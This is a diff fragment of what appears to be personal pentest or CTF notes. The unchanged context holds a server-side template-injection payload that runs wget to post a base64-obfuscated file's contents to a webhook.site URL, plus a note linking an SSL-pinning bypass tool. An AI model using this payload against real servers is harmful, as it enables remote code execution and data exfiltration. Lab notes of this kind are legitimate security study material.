@@ -82,9 +82,7 @@ Commands:
     ${__import__('os').system('wget --post-data "c=$(cat $(echo L3RtcC9mbGFnLnR4dA== | base64 -d) | base64 -w 0)" https://webhook.site/53575034-d72b-47ed-b9a2-a475bd768516')}
     ```
 
-
 Collaborator labs<br>`find . -type f -exec grep -H --colour=always '(Pro)' {} ';'`
-
 
 Apple's annoying certificate pinning:
 - https://github.com/nabla-c0d3/ssl-kill-switch2?tab=readme-ov-file
